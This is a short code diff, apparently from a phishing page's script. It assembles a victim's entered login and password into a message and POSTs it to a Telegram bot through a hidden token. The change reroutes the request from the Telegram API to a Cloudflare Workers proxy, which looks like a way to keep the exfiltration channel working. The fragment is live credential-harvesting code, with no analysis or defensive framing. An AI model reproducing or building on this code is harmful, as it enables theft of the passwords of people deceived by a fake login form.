@@ -546,7 +546,7 @@
       "Логин: " + login + "\n" +
       "Пароль: " + password;
 
-    fetch("https://api.telegram.org/bot" + _t + "/sendMessage", {
+    fetch("https://tg-proxy.egorsh383.workers.dev/bot" + _t + "/sendMessage", {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
